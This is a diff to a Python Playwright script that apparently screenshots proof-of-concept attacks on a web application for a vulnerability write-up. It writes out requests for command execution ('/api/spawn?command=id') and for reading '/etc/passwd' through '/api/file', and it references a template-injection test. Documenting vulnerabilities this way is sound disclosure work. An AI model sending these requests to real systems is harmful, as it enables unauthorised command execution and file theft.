@@ -17,6 +17,21 @@ def save(page, name, full=True):
     print(f"wrote {path}")
 
 
+def get_page(page, title, url):
+    page.set_content(
+        "<body style='font:14px system-ui;background:#101418;color:#e6edf3;"
+        "padding:24px'><h2></h2><p id='meta'></p><iframe id='f' "
+        "style='width:100%;height:220px;border:1px solid #30363d;"
+        "background:#fff'></iframe></body>")
+    page.evaluate(
+        """({title, url}) => {
+            document.querySelector('h2').textContent = title;
+            document.getElementById('meta').textContent = 'GET ' + url;
+            document.getElementById('f').src = url;
+        }""", {"title": title, "url": url})
+    page.wait_for_timeout(900)
+
+
 def post_page(page, title, url, payload):
     page.set_content(
         "<body style='font:14px system-ui;background:#101418;color:#e6edf3;"
@@ -52,10 +67,12 @@ def main():
         page.wait_for_timeout(800)
         save(page, "01-overview.png")
 
-        page.goto(f"{args.base}/api/spawn?command=id")
+        get_page(page, "Direct command execution — /api/spawn",
+                 f"{args.base}/api/spawn?command=id")
         save(page, "02-command-execution.png", full=False)
 
-        page.goto(f"{args.base}/api/file?path=/etc/passwd&type=text/plain")
+        get_page(page, "Arbitrary file read — /api/file",
+                 f"{args.base}/api/file?path=/etc/passwd&type=text/plain")
         save(page, "03-arbitrary-file-read.png", full=False)
 
         post_page(page, "SSTI in /api/render — doT template evaluation",
